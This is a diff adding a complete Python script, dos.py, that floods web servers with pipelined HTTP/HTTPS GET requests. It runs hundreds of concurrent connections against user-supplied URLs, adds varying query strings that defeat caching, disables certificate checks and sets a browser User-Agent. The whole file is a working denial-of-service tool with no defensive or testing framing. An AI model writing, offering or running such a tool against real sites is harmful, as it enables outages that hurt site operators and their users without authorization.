@@ -1,0 +1,121 @@
+# dos.py - asyncio HTTP/HTTPS flood, pipelined. Python 3.8+
+import asyncio, ssl, sys, time, random
+
+HITS = 0
+ERRS = 0
+STOP = None
+
+def parse(u):
+    tls, port, path = True, 443, "/"
+    if "://" in u:
+        sch, u = u.split("://", 1)
+        sch = sch.lower()
+        if sch == "http":
+            tls, port = False, 80
+        elif sch != "https":
+            raise ValueError(u)
+    if "/" in u:
+        hp, path = u.split("/", 1)
+        path = "/" + path
+    else:
+        hp = u
+    if ":" in hp:
+        hp, p = hp.split(":", 1)
+        port = int(p)
+    sep = "&" if "?" in path else "?"
+    return tls, hp, port, path, sep
+
+async def worker(tls, host, port, path, sep, wid, pipe):
+    global HITS, ERRS
+    ctx = None
+    if tls:
+        ctx = ssl.create_default_context()
+        ctx.check_hostname = False
+        ctx.verify_mode = ssl.CERT_NONE
+    n = 0
+    while not STOP.is_set():
+        try:
+            r, w = await asyncio.wait_for(
+                asyncio.open_connection(host, port, ssl=ctx,
+                                        server_hostname=host if tls else None), 5)
+        except Exception:
+            ERRS += 1
+            continue
+        try:
+            batch = []
+            for _ in range(pipe):
+                n += 1
+                batch.append(
+                    f"GET {path}{sep}x={wid}-{n} HTTP/1.1\r\n"
+                    f"Host: {host}\r\n"
+                    "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)\r\n"
+                    "Accept: */*\r\nAccept-Encoding: identity\r\n"
+                    "Connection: keep-alive\r\n\r\n")
+            w.write("".join(batch).encode())
+            await asyncio.wait_for(w.drain(), 5)
+            try:
+                await asyncio.wait_for(r.read(8192), 0.15)
+            except asyncio.TimeoutError:
+                pass
+            HITS += pipe
+        except Exception:
+            ERRS += pipe
+        finally:
+            try:
+                w.close()
+            except Exception:
+                pass
+
+async def main(urls, threads, seconds, pipe):
+    global STOP
+    STOP = asyncio.Event()
+    targets = [parse(u) for u in urls]
+    per = max(1, threads // len(targets))
+    print("\nTargets:")
+    for tls, h, p, pa, _ in targets:
+        print(f"  {'https' if tls else 'http'}://{h}:{p}{pa}")
+    print(f"Threads: {threads}   Pipeline: {pipe}   Runtime: {seconds}s\n")
+
+    tasks = [asyncio.create_task(worker(*t, i, pipe))
+             for t in targets for i in range(per)]
+
+    start = time.time()
+    last = 0
+    while time.time() - start < seconds:
+        await asyncio.sleep(1)
+        print(f"\rrequests: {HITS}   ({HITS - last}/s)   errors: {ERRS}      ",
+              end="", flush=True)
+        last = HITS
+    STOP.set()
+    for t in tasks:
+        t.cancel()
+    await asyncio.gather(*tasks, return_exceptions=True)
+    print(f"\n\nDone. {HITS} requests, {ERRS} failed.")
+
+if __name__ == "__main__":
+    args = sys.argv[1:]
+    threads, seconds, pipe, urls = 300, 60, 10, []
+    i = 0
+    while i < len(args):
+        if args[i] == "-t":
+            threads = int(args[i + 1]); i += 2
+        elif args[i] == "-s":
+            seconds = int(args[i + 1]); i += 2
+        elif args[i] == "-p":
+            pipe = int(args[i + 1]); i += 2
+        else:
+            urls.append(args[i]); i += 1
+    if not urls:
+        print("URL(s), one per line, blank to start:")
+        while True:
+            try:
+                l = input().strip()
+            except EOFError:
+                break
+            if not l:
+                break
+            urls.append(l)
+    try:
+        asyncio.run(main(urls, threads, seconds, pipe))
+    except KeyboardInterrupt:
+        print("\nstopped")
